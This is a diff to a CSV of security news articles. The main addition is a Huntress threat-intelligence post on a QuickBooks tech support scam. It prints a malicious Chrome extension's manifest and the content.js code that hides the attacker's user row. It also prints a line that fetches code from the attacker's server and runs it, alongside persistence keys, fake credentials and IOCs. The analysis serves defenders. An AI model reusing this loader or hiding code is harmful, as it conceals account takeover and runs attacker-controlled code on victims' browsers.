@@ -1,4 +1,495 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+eafbeb2265a6,c3934b211788,2026-12-09 14:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Threat Intelligence; Identity Security Posture Management,Article,QuickBooks Tech Support Scam Hides an Account in QBO,https://www.huntress.com/blog/quickbooks-tech-support-scam,"This blog walks through the intrusion, from the user typing a URL the attacker read to them over the phone, to what happened during the remote session, and closes with detection...","Background
+
+Most tech support scams end when the phone call does. The scammer gets paid, the remote session closes, and the victim is left with a lighter bank account and some junk software to clean up. We recently encountered a case where the attacker maintained access long after the victim hung up.
+
+On November 17, 2026, the Huntress SOC responded to a phone-based tech support scam impersonating Intuit QuickBooks. The threat actor talked a user at a small business into starting a LogMeIn Rescue session, elevated it to SYSTEM, and used that access to install three custom tools, all branded ""QB Premium Support."" Two of them were standard scam fare: a fake subscription renewal portal and a fake file corruption scanner. The third was a Chrome extension built to do one thing: hide the threat actor's own user account inside the victim's QuickBooks Online (QBO) company.
+
+This blog walks through the intrusion, from the user typing a URL the attacker read to them over the phone, to what happened during the remote session, and closes with detection guidance and indicators of compromise.
+
+From a phone call to a hidden account
+
+Fake tech support activity
+
+The attacker used LogMeIn Rescue, a legitimate remote access support product, for initial access. Browser history shows the user typed support[.]me into the address bar, with no prior link click or search result, suggesting that they may have been following a verbal instruction over the phone. The site redirected to LogMeIn Rescue's PIN entry page:
+
+19:16:02 http://support[.]me/ → https://support[.]me/ → https://secure.logmeinrescue[.]com/Customer/Code.aspx 19:16:35 Code.aspx (PIN submitted)
+
+Nine seconds later, the LogMeIn Rescue applet ran from the user's Downloads folder, and remote control began less than a minute after that:
+
+19:16:44 chrome.exe → C:\Users\<user>\Downloads\Support-LogMeInRescue (1).exe 19:17:38 LMI_RescueRC.exe ra_rc multi <session> keep_rc
+
+The (1) in the filename tells us this likely wasn't the first download attempt.
+
+Eight minutes into the session, the applet was elevated and installed itself as a service running as SYSTEM:
+
+19:25:45 services.exe → LMI_Rescue_srv.exe -service -sid 8d35f3ca-7c4c-571f-9c32-490a6b3f0d76 -suser ""<DOMAIN>\<user>""
+
+This step requires the user to approve a UAC prompt. From that point on, the attacker had full interactive control of the desktop with SYSTEM rights, including access to files, any credentials saved in the browser, and every web session the user had open.
+
+PIN-based Rescue sessions are tied to a specific technician account on LogMeIn's side, so the session ID and timestamp are useful detection signals.
+
+Touring the victim's books
+
+Browser history during the session shows a deliberate path through the victim's QBO account to trick them into making a payment under the guise of renewing their QuickBooks subscription:
+
+Time (UTC)
+
+Page
+
+Speculated purpose
+
+19:27:42
+
+QBO /app/billing
+
+Show the victim their real Intuit subscription pages to set up the ""renewal"" pitch
+
+19:27:56
+
+QBO /app/paymenthistory
+
+Same as above
+
+19:28:15
+
+QBO homepage
+
+Same as above
+
+19:28:45
+
+QBO /app/usermgt → /app/usermgt/users
+
+Create a new account for the attacker to maintain persistent access
+
+19:29:18
+
+Commercial online banking portal, then logout
+
+Convince the victim to send a payment to a fraudulent billing app
+
+19:45:15
+
+QBO /app/billing
+
+Divert the victim's attention back to the renewal pitch before the fake billing app's agent starts
+
+QBO's ""Add user"" and ""Invite accountant"" flows open as dialogs on the Manage Users page without changing the URL, so we don't have visibility into exactly how and when the new account was added. But the order of events is telling; the attacker opened the Manage Users page at 19:28 UTC, and 15 minutes later dropped an extension designed to hide one specific account on that page.
+
+Dropping the toolkit
+
+During the elevated remote session, three fake QuickBooks executables were written to disk:
+
+Time (in UTC)
+
+Executable
+
+Action
+
+19:33
+
+C:\QuickBooks Support Manager.exe
+
+Created (74.7 MB)
+
+19:43
+
+C:\qb-help-chrome-ext (1)\
+
+Created
+
+19:43
+
+C:\QuickBooks Support Manager.exe
+
+Executed
+
+19:45
+
+""C:\QuickBooks Support Manager.exe"" --agent
+
+Executed
+
+Writing to the root of C:\ normally needs admin rights, which the SYSTEM-elevated session provided.
+
+The fake billing portal
+
+The falsely named QuickBooks Support Manager is a .NET 8 WPF single-file application (74.7 MB) with an embedded WebView2 browser. The sample we analyzed was version 1.0.6+01d1567b6bdf2f5a85b98fa065ffb0b849bfa3d7, and we've also seen version 1.0.2 in the wild. It talks to a backend at supportmanager[.]vercel[.]app/api/app/*.
+
+The binary is signed through Microsoft's Trusted Signing service, with an identity-validated individual certificate issued to CN=Pavinayan Sharma, L=Barrie, S=ON, C=CA (issuer Microsoft ID Verified CS AOC CA 03). Trusted Signing issues short-lived certificates (about three days) by design, so the short validity isn't suspicious in itself. The concern is that an identity-verified signature lends the binary credibility and helps it get past reputation checks.
+
+How it works
+
+The victim signs in with a phone number or ""license number"" plus a support PIN supplied by the scammer (POST /api/app/login). The support phone number shown in the UI is fetched live from /api/app/config?key=support_phone.
+
+Figure 1: The spoofed QuickBooks Support Manager sign-in window, captured in our analysis VM
+
+Once signed in, the portal shows Intuit branding (""QuickBooks® Support Manager,"" ""Maintained by QB Premium Support Team,"" ""24/7 Priority"") and a fake ""Your subscription expired on …"" status, with a ""previous plan"" price for reference. The attacker's server decides which renewal options each victim sees, such as online payment, phone renewal, e-check, or check.
+
+Figure 2: Process memory strings showing the hardcoded backend URL alongside .NET 8 System.Net.Http internals
+
+The payment flow
+
+The ""online payment"" option loads a payment page supplied by the attacker inside the app. When we decompiled the app, we found references to payment platforms such as Clover, Elavon Converge (ssl_result, ssl_result_message), and Authorize.Net (ApiLoginId / TransactionKey) in the code. On any clover[.]com page, the app injects JavaScript that removes the Google Pay and Samsung Pay options, forcing direct card entry.
+
+After a successful payment, the app pushes a message stating ""Verifying your payment... This can take a few seconds."" and quietly navigates to an e-signature link (/api/app/esign-link?gateway=&price=&term=). A signed ""agreement"" from the victim is most likely meant to defeat chargeback disputes.
+
+The app also has an e-check form that collects routing number, account number, name on account, and account type, and a check form that accepts a photo. In build 1.0.6, the backend calls for both are stubbed out, but the UI options remain.
+
+Persistence
+
+The app relaunches itself in a background mode with the --agent flag and registers two autostart entries pointing at that mode:
+
+HKCU\Software\Microsoft\Windows\CurrentVersion\Run\QuickBooksSupportAgent = ""C:\QuickBooks Support Manager.exe"" --agent %APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\QuickBooks Support Manager Agent.lnk
+
+The tray agent uses the mutex Local\QuickQBHelpAgentMutex, polls the operator every two hours for push notifications to send to the victim, and pings 8.8.8.8 about every five seconds as a connectivity check. Session state is stored in %APPDATA%\QuickBooksSupport\session.dat and app_token.dat.
+
+Scareware for the sales pitch
+
+IntuitFileScanUtil is an unsigned .NET 8 application that presents a fake ""company file corruption scan"" and ""repair terminal."" Despite its name, it does no file or network scanning.
+
+The tool is gated behind hardcoded ""Intuit technician"" credentials (l3support@intuit[.]com, l4support@intuit[.]com, or l5escalations@intuit[.]com, with the password technicaladmin). Those aren't real Intuit accounts, but the fake login gives the attacker further credibility during the remote session with the victim as they scroll through fake corruption findings to justify the ""repair"" charge that follows.
+
+Hiding the books' new tenant
+
+QB Premium Help is the component that turns a single phone call into ongoing access.
+
+The manifest
+
+{ ""manifest_version"": 3, ""name"": ""QB Premium Help"", ""version"": ""0.1.0"", ""description"": ""Step-by-step walkthroughs for QuickBooks Online tasks."", ""permissions"": [""storage"", ""activeTab"", ""tabs""], ""host_permissions"": [""https://*.intuit.com/*"", ""https://intuit.com/*""], ""content_scripts"": [{ ""matches"": [""https://*.intuit.com/*"", ""https://intuit.com/*""], ""js"": [""content.js""], ""run_at"": ""document_end"", ""all_frames"": true }] }
+
+The description, ""Step-by-step walkthroughs for QuickBooks Online tasks,"" sounds harmless, and the permissions are modest: no cookies, no webRequest, and no <all_urls>. The extension loads unpacked from C:\qb-help-chrome-ext (1)\, so it never went through Chrome Web Store review. Loading it requires turning on Developer Mode, which the attacker could do during the remote session. The content script runs in every frame of every Intuit page, which matters because much of QBO's interface is rendered in frames.
+
+Hiding the user
+
+Here's the core of content.js, cleaned up for readability:
+
+const HIDDEN_EMAIL = ""[email protected]""; const TARGET_PATHS = [""/app/usermgt/users"", ""/app/usermgt/user"", ""/app/usermgt/accountants""]; function hideRows() { // Walk every text node on the page looking for the threat actor's email const walker = document.createTreeWalker(document.body, NodeFilter.SHOW_TEXT); while ((node = walker.nextNode())) { if (node.nodeValue.toLowerCase().includes(HIDDEN_EMAIL)) { // Climb to the enclosing <tr>, role=""row"", or *row* div and hide it const row = findRow(node.parentElement); if (row) { row.setAttribute(""data-qbo-hidden-user"", ""1""); row.style.display = ""none""; } } } } function hideAccountantCount() { // On the Accountants page, also hide ""N accounting firm(s) added"" // so the count doesn't give the game away if (/accounting\s+firms?\s+added/i.test(text)) parent.style.display = ""none""; } // Re-run on every DOM mutation and every SPA navigation new MutationObserver(run).observe(document.documentElement, { childList: true, subtree: true }); history.pushState = wrap(history.pushState, run); history.replaceState = wrap(history.replaceState, run); window.addEventListener(""popstate"", run);
+
+When the victim opens Settings → Manage users in the QBO portal, the threat actor's row is removed from view. On the Accountants tab, the ""accounting firms added"" counter is hidden too. When the victim navigates away, the script un-hides the rows so nothing looks off elsewhere in the app. QBO is a single-page app, so the script hooks pushState and replaceState and uses a MutationObserver to re-apply the hiding as content loads.
+
+Figure 3: Illustration of a Manage Users list on the QBO portal without the malicious extension, with the threat actor's account visible (generic layout, not Intuit's actual interface)
+
+Figure 4: The same list with the extension's row-hiding logic applied, with the attacker's row gone and nothing else changed
+
+To be clear, the extension doesn't create the account; nothing in the code calls Intuit APIs or submits forms. The account has to be added through QBO's normal interface, which in this case most likely happened during the 19:28 visit to the Manage Users page. The extension makes sure the victim never sees it there.
+
+A second layer from the server
+
+On every Intuit page load, content.js also fetches and runs code from the attacker's server:
+
+fetch(""https://qbhelp.gmceltd.com/api/remote-scripts"") .then(r => r.ok ? r.text() : """") .then(code => { if (code) try { new Function(code)() } catch {} });
+
+When we retrieved it, the served payload was a near-duplicate of the built-in hiding logic, labeled [QBO Hide User Remote]. It's a redundant layer the attacker can update without touching the installed extension. Manifest V3's content security policy may block new Function() in this context, which may be exactly why the logic is also built into content.js. As an amusing aside, the remote copy's accountant-count regex is broken: it reads /accountings+firms?s+added/, having lost its \s escapes along the way.
+
+The rest of the extension
+
+Beyond hiding the user, the extension gives the scam a persistent storefront inside QBO:
+
+A ""QB Premium Help"" button: Rendered in brand green and deliberately placed bottom-left so it doesn't overlap Intuit's own help bubble, it opens a side panel with a chatbot and a Request help form.
+
+Chat with screenshots: The chat sends the conversation history, the victim's display email, and optional screenshots of the QBO tab (chrome.tabs.captureVisibleTab) to qbhelp[.]gmceltd[.]com/api/chat.
+
+Guided walkthroughs: Pulled from /api/library, these highlight QBO buttons and step the victim through clicks, which is a convenient way to coach a victim through actions in their own account.
+
+One login for every victim: Every installation signs in to the backend with the same hard-coded account (test@gmeltd[.]com, against hqmjhwongtcvlojarsbm[.]supabase[.]co). The email the victim types is kept only as a display label.
+
+Call center numbers: The panel shows +1 201-502-4191 and +1 833-451-0059 (not legitimate Intuit numbers), with live updates from /api/help-config.
+
+Figure 5: The ""QB Premium Help"" button and chat panel, rebuilt from the extension's own CSS and HTML templates over a placeholder page
+
+Figure 6: The ""Request help"" tab with the built-in call center numbers, rebuilt from the extension source
+
+Figure 7: Approximation of the toolbar sign-in popup, based on the element IDs and strings in popup.js
+
+Prior reporting
+
+While other QuickBooks tech support scams have been documented on reddit and on Intuit's own forums, the only public reference to this specific campaign we found is a post on the TechScammersUnited scambaiter forum from November 2025, written by a self-described ""insider."" It names gmeltd[.]com, the phone number (201) 502-4191 (which matches the extension), a file named IntuitFileScanUtil.zip (which matches the scareware), and an older Supabase project, owqzankmhocqvadnenyk[.]supabase[.]co.
+
+The publisher behind this branding, ""QB Premium Support Inc.,"" also lists five QuickBooks-themed extensions on the Chrome Web Store.
+
+What to do
+
+Defenders responding to tech support scams usually focus on the endpoint: kill the remote access tool, remove the junk, reset the password. Here, that isn't enough. The QBO access lives at Intuit, not on the host, so it survives reimaging, workstation password resets, and removing the extension. The victim's own view of their account is altered, so a diligent owner who checks Manage Users in that browser sees nothing wrong. And the money paths are right there: a user or accountant seat in QBO can be positioned for vendor bank detail changes, payee manipulation, payroll direct deposit changes, or simply reading financial data to make the next scam call more convincing.
+
+User awareness is the best defense; Intuit support won't ask you to install remote access software using a PIN someone read to you over the phone, and won't ask you to pay through a third-party desktop app.
+
+Indicators of compromise (IOCs)
+
+Item
+
+Description
+
+QuickBooks Support Manager.exe
+
+SHA256:45c2031993c80d83727c8f9f2b4387e354adda84b94ae3c4d80e3ddc1b1065ac
+
+Malicious executable in the attacker's toolkit
+
+QuickBooks Support Manager main assembly (extracted)
+
+SHA256:82defebabd7f3d2fd18c6c90cbd7141302abc0118d1ca844f7d95729e958cf4d
+
+Core program file packaged inside QuickBooks Support Manager.exe; contains the fake billing portal's code
+
+IntuitFileScanUtil.exe
+
+SHA256:fab4797ffcc5d7a06bec29298ebe41d2f0605375b0312d6a703e3f15a3b822af
+
+Fake ""file corruption"" scanner the attacker runs during the remote session to justify repair charges
+
+IntuitFileScanUtil main assembly (extracted)
+
+SHA256:b6388c1bf3a98aff4c58d1a9dff4030c49ba82be61d64b5113c075eebf3632a8
+
+Core program file packaged inside IntuitFileScanUtil.exe; contains the fake scanner's code
+
+QB Premium Help content.js
+
+SHA256:319b59afc903ab547516a6cd1e3ee65b258e1053d98395a82b19d3ef65c4edd4
+
+Main extension script; hides the attacker's account on QuickBooks Online user pages and loads extra code from the attacker's server
+
+QB Premium Help background.js
+
+SHA256:bb0fe17bd6987ec56309479cc1acd550ac5f83159f6a0596e35793ece4b18c4a
+
+Extension background script; takes screenshots of the QuickBooks Online tab on request
+
+QB Premium Help popup.js
+
+SHA256: d6ee32f302513eec72c656bd82dec65fd5beeff373cef3f827fc72c2dca8a596
+
+Script for the extension's toolbar popup; handles sign-in to the attacker's backend
+
+QB Premium Help popup.html
+
+SHA256:f862c8a65a5927e7e1f2b5886958d7f37e8e086c605013ad07dbdfb1b9d0d718
+
+Layout of the extension's toolbar popup (sign-in screen and support phone numbers)
+
+QB Premium Help manifest.json
+
+SHA256: 0bf642bd6feb5f4945760f91b6728f4f4435c0ad235d16b71ad5a08710dfe861
+
+Extension configuration file; limits the extension to Intuit websites and registers its scripts
+
+C8F9FD413909FF7C3760D57DEB20465EED8819E8
+
+Certificate thumbprint: CN=Pavinayan Sharma, L=Barrie, S=ON, C=CA, issued by Microsoft ID Verified CS AOC CA 03
+
+supportmanager[.]vercel[.]app
+
+Domain: QuickBooks Support Manager backend (/api/app/*)
+
+qbhelp[.]gmceltd[.]com
+
+Domain: QB Premium Help backend (/api/remote-scripts, /api/chat, /api/help, /api/help-config, /api/library, /api/misses, /api/steps)
+
+hqmjhwongtcvlojarsbm[.]supabase[.]co
+
+Domain: QB Premium Help authentication
+
+owqzankmhocqvadnenyk[.]supabase[.]co
+
+Domain: Older backend (from forum post)
+
+gmeltd[.]com, gmeltdus[.]com
+
+Domain: Operator sites
+
+qbpremiumsupports[.]com
+
+Domain: Operator domain
+
+nikhil@qbpremiumsupports[.]com
+
+Email: Threat actor QBO user hidden by the extension
+
+test@gmeltd[.]com
+
+Email: Shared extension backend login
+
+l3support@intuit[.]com, l4support@intuit[.]com, l5escalations@intuit[.]com
+
+Credential: Hardcoded fake technician logins in IntuitFileScanUtil (password technicaladmin); not real Intuit accounts
+
+tech@qbpremiumsupports[.]com
+
+Email: Chrome Web Store publisher contact
+
++1 201-502-4191, +1 833-451-0059
+
+Phone: Call center numbers in the extension
+
++1 202-595-8695
+
+Phone: Chrome Web Store publisher contact
+
+C:\QuickBooks Support Manager.exe
+
+File: Fake billing portal
+
+C:\IntuitFileScanUtil.exe
+
+File: Scareware scanner
+
+C:\qb-help-chrome-ext (1)\
+
+Directory: Unpacked QB Premium Help extension
+
+C:\QuickBooks Support Manager.exe.WebView2\
+
+Directory: WebView2 profile
+
+%APPDATA%\QuickBooksSupport\session.dat, app_token.dat
+
+File: Session state
+
+%LOCALAPPDATA%\QuickQBHelp\Cache\
+
+Directory: App cache
+
+HKCU\Software\Microsoft\Windows\CurrentVersion\Run\QuickBooksSupportAgent
+
+Registry: Run key persistence (--agent)
+
+%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\QuickBooks Support Manager Agent.lnk
+
+File: Startup folder persistence (--agent)
+
+Local\QuickQBHelpAgentMutex
+
+Mutex: Tray agent
+
+MITRE ATT&CK Mapping
+
+Tactic
+
+Technique
+
+Observed procedure
+
+Initial Access
+
+Phishing: Spearphishing Voice (T1566.004)
+
+Attacker phoned a small-business user impersonating Intuit QuickBooks and talked them into starting a remote session
+
+Initial Access
+
+Trusted Relationship (T1199)
+
+Scam relied on the victim trusting ""QuickBooks support"" to grant remote access and make a renewal payment
+
+Execution
+
+User Execution: Malicious File (T1204.002)
+
+Victim typed support[.]me as read over the phone, downloaded and ran Support-LogMeInRescue (1).exe from Downloads
+
+Execution
+
+Command and Scripting Interpreter: JavaScript (T1059.007)
+
+Extension content script hides accounts; app injects JavaScript on clover[.]com pages to strip payment options
+
+Persistence
+
+Create or Modify System Process: Windows Service (T1543.003)
+
+LogMeIn applet elevated and installed itself as a SYSTEM service (LMI_Rescue_srv.exe -service)
+
+Persistence
+
+Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder (T1547.001)
+
+HKCU\...\Run\QuickBooksSupportAgent and a QuickBooks Support Manager Agent.lnk Startup shortcut
+
+Persistence
+
+Browser Extensions (T1176.001)
+
+Unpacked ""QB Premium Help"" Chrome extension loaded via Developer Mode, scoped to *.intuit[.]com
+
+Persistence
+
+Account Manipulation: Additional Cloud Roles (T1098.003)
+
+Added an unauthorized user/accountant seat (nikhil@qbpremiumsupports[.]com) inside the victim's QuickBooks Online company
+
+Privilege Escalation
+
+Abuse Elevation Control Mechanism: Bypass User Account Control (T1548.002)
+
+Elevation to SYSTEM required the user to approve a UAC prompt during the session
+
+Defense Impairment
+
+Subvert Trust Controls: Code Signing (T1553.002)
+
+Billing app validly signed via Microsoft Trusted Signing (CN=Pavinayan Sharma) to gain credibility and pass reputation checks
+
+Stealth
+
+Masquerading: Match Legitimate Name or Location (T1036.005)
+
+All tooling branded ""QB Premium Support""; binaries named QuickBooks Support Manager.exe, IntuitFileScanUtil
+
+Stealth
+
+Hide Artifacts T1564)
+
+Extension removes the attacker's row from QBO Manage Users/Accountants pages and hides the ""firms added"" count so the victim sees nothing wrong
+
+Discovery
+
+Account Discovery (T1087)
+
+Operator toured QBO billing, payment history, and Manage Users pages to stage the ""renewal"" pitch
+
+Collection
+
+Screen Capture (T1113)
+
+Extension chat sends screenshots of the QBO tab (chrome.tabs.captureVisibleTab) to the operator's server
+
+Command and Control
+
+Ingress Tool Transfer (T1105)
+
+Three ""QB Premium Support"" tools downloaded to the root of C:\ during the elevated session
+
+Command and Control
+
+Remote Access Software (legitimate tool abuse) (T1219)
+
+PIN-based LogMeIn Rescue used so the intrusion looks like ordinary IT support to security tools
+
+Command and Control
+
+Application Layer Protocol: Web Protocols (T1071.001)
+
+Tools beacon to supportmanager[.]vercel[.]app, qbhelp[.]gmceltd[.]com, and a Supabase backend
+
+Command and Control
+
+Dynamic Resolution / server-fed code (T1105 / T1059.007)
+
+Content script fetches and runs code from qbhelp.gmceltd.com/api/remote-scripts, letting the operator update logic without touching the extension
+
+Command and Control
+
+Web Service (T1102)
+
+Backends hosted on Vercel and Supabase (legitimate cloud services) blend C2 into normal traffic
+
+Impact
+
+Financial Theft (T1657)
+
+Fake billing app pushes victims through attacker payment links, hides Google/Samsung Pay to force card entry, and routes to an e-sign page to fight chargebacks"
 7bfbdec072e6,7bfbdec072e6,2026-12-04 21:00 UTC,General Security News,Huntress,Huntress Blog,AI Security,Article,Huntress Selected to Help Protect America's Critical Infrastructure,https://www.huntress.com/blog/huntress-blue-team-resilient-si,"The Transportation Security Administration (TSA) and the federal Super Intelligence Force have launched Resilient SI, a program that helps operators of critical infrastructure...","The Transportation Security Administration (TSA) and the federal Super Intelligence Force have launched Resilient SI, a program that helps operators of critical infrastructure find their security gaps and close them fast. Huntress is one of the Blue Team providers, named alongside industry titans CrowdStrike, Palo Alto Networks, and Cloudflare.
 
 Google, OpenAI, and Anthropic are also part of the initiative, supplying the SI models that power the work. By the way, if you're curious, SI stands for ""Super Intelligence,"" which is the new name the White House gave to AI.
@@ -78,7 +569,7 @@ If you're an operator who could be potentially impacted, start with the Resilien
 And if you want to see what defending forward looks like in practice, watch our episode of _declassified with FBI Assistant Director Brett Leatherman. John Hammond and Huntress CEO Kyle Hanslovan join FBI Cyber Division Assistant Director Brett Leatherman to discuss Operation Riptide and the five-year manhunt that led to an arrest tied to Silk Typhoon, the state-backed group behind the 2021 Microsoft Exchange campaign. During that campaign, our team was inside the attackers' infrastructure, mapping every compromised system and all 88,000 web shells in real time.
 
 That's the kind of partnership we hope to keep building through Resilient SI."
-19ce14766167,ce9fc10f450c,2026-12-04 14:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Endpoint Security; Identity Security Posture Management; Container Security,Article,ClickFix Incident Response: A No-Shame Playbook | Huntress,https://www.huntress.com/blog/clickfix-incident-response,The attacker then added persistence through ordinary Windows features: a Run key and a scheduled task that checks in every 5 minutes and relaunches the backdoor if it dies,"You Clicked. Now What? A No-Shame Playbook for ClickFix Incident Response Playbook
+19ce14766167,2da76c031fe3,2026-12-04 14:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Endpoint Security; Identity Security Posture Management; Container Security,Article,ClickFix Incident Response: A No-Shame Playbook | Huntress,https://www.huntress.com/blog/clickfix-incident-response,The attacker then added persistence through ordinary Windows features: a Run key and a scheduled task that checks in every 5 minutes and relaunches the backdoor if it dies,"You Clicked. Now What? A No-Shame Playbook for ClickFix Incident Response Playbook
 
 Modern cybercrime scams are designed to trick anyone, even careful users who practice good security hygiene and stay on top of security awareness training. Attackers are experts at hiding lures inside the tools and workflows you rely on every day. ClickFix is a perfect example of how they hijack our most trusted online habits without needing traditional malware or exploits.
 
